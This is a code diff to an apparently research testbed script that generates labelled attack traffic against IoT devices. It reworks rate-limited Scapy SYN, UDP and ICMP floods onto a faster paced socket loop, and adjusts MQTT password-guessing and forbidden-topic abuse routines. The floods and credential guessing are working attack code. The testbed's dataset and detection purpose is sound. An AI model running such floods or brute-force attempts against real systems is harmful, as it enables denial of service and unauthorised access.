@@ -37,6 +37,7 @@ devices) to reach the broker, and has no direct route to the upstream network.
 
 Every event is one JSON line on stdout (ground truth, ADR-003). Deterministic from SEED.
 """
+import errno
 import json
 import os
 import random
@@ -65,11 +66,12 @@ BENIGN_AFTER_S = float(os.environ.get("BENIGN_AFTER_S", "20"))
 BENIGN_PERIOD_S = float(os.environ.get("BENIGN_PERIOD_S", "2.0"))
 BENIGN_MIX = os.environ.get("BENIGN_MIX", "0") == "1"
 BENIGN_AUTH_EVERY = int(os.environ.get("BENIGN_AUTH_EVERY", "25"))
-COAP_PEER = os.environ.get("COAP_PEER", "10.10.2.32")       # upstream services: an iot_lan peer would not cross the gateway
-MODBUS_PEER = os.environ.get("MODBUS_PEER", "10.10.2.22")
+COAP_PEER = os.environ.get("COAP_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".32"       # upstream services: an iot_lan peer would not cross the gateway
+MODBUS_PEER = os.environ.get("MODBUS_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".22"
 SPORTS = tuple(int(p) for p in (os.environ.get("ATTACK_SPORTS") or "1024-65535").split("-"))
 SCAN_BIND = bool(os.environ.get("ATTACK_SPORTS"))           # connect() scans pick a kernel port unless a range is set
 ICMP_RANDOM_ID = os.environ.get("ICMP_RANDOM_ID", "0") == "1"  # pre-phase-3 behaviour: a new echo id per packet
+CLIENT_ID = os.environ.get("ATTACK_CLIENT_ID") or DEVICE_ID  # topic abuse from a device that keeps its own session
 # Testbed-only credentials (broker password file is built from the first pair in brokers/Dockerfile).
 GOOD_USER, GOOD_PASS = "operator", "iot-demo-pass"
 
@@ -80,24 +82,51 @@ def log(event, **kw):
     print(json.dumps({"ts": time.time(), "device_id": DEVICE_ID, "event": event, **kw}) + "\n", end="", flush=True)  # one write per line: two threads (paho) or processes must not interleave events
 
 
-def syn_flood():
-    """Rate-limited SYN flood using Scapy L3 sends. Bounded by rate and duration."""
-    from scapy.all import IP, TCP, send  # imported here so scan_port needs no scapy
+MAX_LAG = 2  # intervals a late sender may catch up back to back; older backlog is dropped
+
+
+def paced_loop(interval, duration, send_one, clock=time.monotonic, sleep=time.sleep):
+    """Call send_one(n) against absolute deadlines (start + n * interval) until start + duration, so the
+    time a send takes is not added to the period. Returns (sent, elapsed_s)."""
+    start = due = clock()
+    end = start + duration
+    sent = 0
+    while max(due, clock()) < end - 1e-9:
+        send_one(sent)
+        sent += 1
+        due = max(due + interval, clock() - MAX_LAG * interval)
+        sleep(max(0.0, min(due, end) - clock()))
+    return sent, clock() - start
+
+
+def send_flood(build, begin):
+    """Run one flood over a single reused L3 socket (scapy send() opens and closes one per packet,
+    about 27 ms). Same socket class as send(), so the frames differ only in timing."""
+    from scapy.all import conf
 
     pps = min(RATE_PPS, MAX_PPS)
-    interval = 1.0 / pps
-    deadline = time.time() + DURATION_S
-    sent = 0
-    log("flood_begin", target=TARGET_IP, port=TARGET_PORT, rate_pps=pps, duration_s=DURATION_S)
-    while time.time() < deadline:
-        pkt = IP(dst=TARGET_IP) / TCP(sport=rng.randint(*SPORTS), dport=TARGET_PORT,
-                                      flags="S", seq=rng.randint(0, 2**32 - 1))
-        send(pkt, verbose=0)
-        sent += 1
-        if sent % 100 == 0:
-            log("flood_progress", sent=sent)
-        time.sleep(interval)
-    log("flood_end", sent=sent)
+    sock = conf.L3socket()
+    log("flood_begin", **begin, rate_pps=pps, duration_s=DURATION_S)
+
+    def one(n):
+        sock.send(build(n))
+        if (n + 1) % 100 == 0:
+            log("flood_progress", sent=n + 1)
+
+    try:
+        sent, elapsed = paced_loop(paced(RATE_PPS), DURATION_S, one)
+    finally:
+        sock.close()
+    log("flood_end", sent=sent, requested_pps=pps, achieved_pps=round(sent / elapsed, 3), elapsed_s=round(elapsed, 3))
+
+
+def syn_flood():
+    """Rate-limited SYN flood. Bounded by rate and duration."""
+    from scapy.all import IP, TCP  # imported here so scan_port needs no scapy
+
+    send_flood(lambda n: IP(dst=TARGET_IP) / TCP(sport=rng.randint(*SPORTS), dport=TARGET_PORT,
+                                                flags="S", seq=rng.randint(0, 2**32 - 1)),
+               {"target": TARGET_IP, "port": TARGET_PORT})
 
 
 def port_scan():
@@ -132,25 +161,17 @@ def paced(pps):
 
 
 def flood(kind):
-    """Shared bounded loop for the packet floods: build one packet, send, sleep, until the deadline."""
-    from scapy.all import ICMP, IP, UDP, Raw, send
+    """UDP and ICMP floods: one packet per deadline."""
+    from scapy.all import ICMP, IP, UDP, Raw
 
-    interval = paced(RATE_PPS)
-    deadline = time.time() + DURATION_S
-    sent = 0
     echo_id = rng.randint(0, 65535)  # one id per flood, seq increments, as common ping tools do
-    log("flood_begin", kind=kind, target=TARGET_IP, port=TARGET_PORT, rate_pps=min(RATE_PPS, MAX_PPS), duration_s=DURATION_S)
-    while time.time() < deadline:
+
+    def build(n):
         if kind == "udp":
-            pkt = IP(dst=TARGET_IP) / UDP(sport=rng.randint(*SPORTS), dport=TARGET_PORT) / Raw(rng.randbytes(64))
-        else:
-            pkt = IP(dst=TARGET_IP) / ICMP(id=rng.randint(0, 65535) if ICMP_RANDOM_ID else echo_id, seq=sent & 0xFFFF) / Raw(rng.randbytes(56))
-        send(pkt, verbose=0)
-        sent += 1
-        if sent % 100 == 0:
-            log("flood_progress", sent=sent)
-        time.sleep(interval)
-    log("flood_end", sent=sent)
+            return IP(dst=TARGET_IP) / UDP(sport=rng.randint(*SPORTS), dport=TARGET_PORT) / Raw(rng.randbytes(64))
+        return IP(dst=TARGET_IP) / ICMP(id=rng.randint(0, 65535) if ICMP_RANDOM_ID else echo_id, seq=n & 0xFFFF) / Raw(rng.randbytes(56))
+
+    send_flood(build, {"kind": kind, "target": TARGET_IP, "port": TARGET_PORT})
 
 
 def host_sweep():
@@ -160,7 +181,7 @@ def host_sweep():
     from scapy.all import ARP, ICMP, IP, Ether, send, sendp
 
     own = os.environ.get("OWN_IP", "10.10.1.66")
-    lan = ip_network(os.environ.get("OWN_NET", "10.10.1.0/24"))
+    lan = ip_network(os.environ.get("OWN_NET") or own + "/24", strict=False)
     targets = [str(h) for c in SWEEP_CIDRS.split(",") for h in (ip_network(c, strict=False).hosts()) if str(h) != own]
     interval = paced(RATE_PPS)
     deadline = time.time() + DURATION_S
@@ -186,19 +207,37 @@ def _lenstr(b):
     return len(b).to_bytes(2, "big") + b
 
 
+def next_port(n):
+    """n-th source port of the confined range."""
+    return SPORTS[0] + n % (SPORTS[1] - SPORTS[0] + 1)
+
+
 def mqtt_auth_abuse():
     """Hand-built MQTT 3.1.1 CONNECT with a wrong password, one TCP connection per attempt."""
     users = ["admin", "root", "mqtt", GOOD_USER]          # a real username with wrong passwords too
     words = ["admin", "password", "123456", "mqtt", "letmein", "iot", "secret"]  # never GOOD_PASS
     interval = paced(RATE_PPS)
     deadline = time.time() + DURATION_S
-    tried = refused = 0
+    tried = refused = used = in_use = 0
     log("auth_abuse_begin", target=TARGET_IP, port=AUTH_PORT, attempts_per_s=min(RATE_PPS, MAX_PPS))
     while time.time() < deadline:
         u, p = rng.choice(users), rng.choice(words)
         body = b"\x00\x04MQTT\x04\xc2\x00\x1e" + _lenstr(f"abuse-{tried}".encode()) + _lenstr(u.encode()) + _lenstr(p.encode())
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(1.0)
+        while True:
+            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            s.settimeout(1.0)
+            if not SCAN_BIND:
+                break
+            try:
+                s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+                s.bind(("", next_port(used)))
+                used += 1
+                break
+            except OSError as e:
+                if e.errno != errno.EADDRINUSE:
+                    raise
+                used += 1; in_use += 1
+                s.close()
         try:
             s.connect((TARGET_IP, AUTH_PORT))
             s.sendall(b"\x10" + bytes([len(body)]) + body)
@@ -213,7 +252,7 @@ def mqtt_auth_abuse():
         if tried % 25 == 0:
             log("auth_abuse_progress", tried=tried, refused=refused)
         time.sleep(interval)
-    log("auth_abuse_end", tried=tried, refused=refused)
+    log("auth_abuse_end", tried=tried, refused=refused, **({"ports_in_use": in_use} if SCAN_BIND else {}))
 
 
 def mqtt_topic_abuse():
@@ -224,12 +263,21 @@ def mqtt_topic_abuse():
     forbidden = ["admin/config", "factory/plc-01/setpoint", "home/smart-plug-01/cmd", "home/temp-sensor-01/cmd"]
     interval = paced(RATE_PPS)
     deadline = time.time() + DURATION_S
-    rounds = denied_ops = 0
+    rounds = denied_ops = used = in_use = 0
     log("topic_abuse_begin", target=TARGET_IP, port=TARGET_PORT, rounds_per_s=min(RATE_PPS, MAX_PPS))
     while time.time() < deadline:
-        c = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2, client_id=DEVICE_ID, clean_session=True)
+        c = mqtt.Client(mqtt.CallbackAPIVersion.VERSION2, client_id=CLIENT_ID, clean_session=True)
         try:
-            c.connect(TARGET_IP, TARGET_PORT, keepalive=10)
+            while True:
+                bind = {"bind_port": next_port(used)} if SCAN_BIND else {}
+                used += 1
+                try:
+                    c.connect(TARGET_IP, TARGET_PORT, keepalive=10, **bind)
+                    break
+                except OSError as e:
+                    if not bind or e.errno != errno.EADDRINUSE:
+                        raise
+                    in_use += 1
             c.loop_start()
             c.subscribe("$SYS/#"); c.subscribe("admin/#")
             for t in rng.sample(forbidden, 2):
@@ -243,7 +291,7 @@ def mqtt_topic_abuse():
             c.loop_stop(); c.disconnect()
         rounds += 1
         time.sleep(interval)
-    log("topic_abuse_end", rounds=rounds, denied_ops_attempted=denied_ops)
+    log("topic_abuse_end", rounds=rounds, denied_ops_attempted=denied_ops, **({"ports_in_use": in_use} if SCAN_BIND else {}))
 
 
 def coap_get():
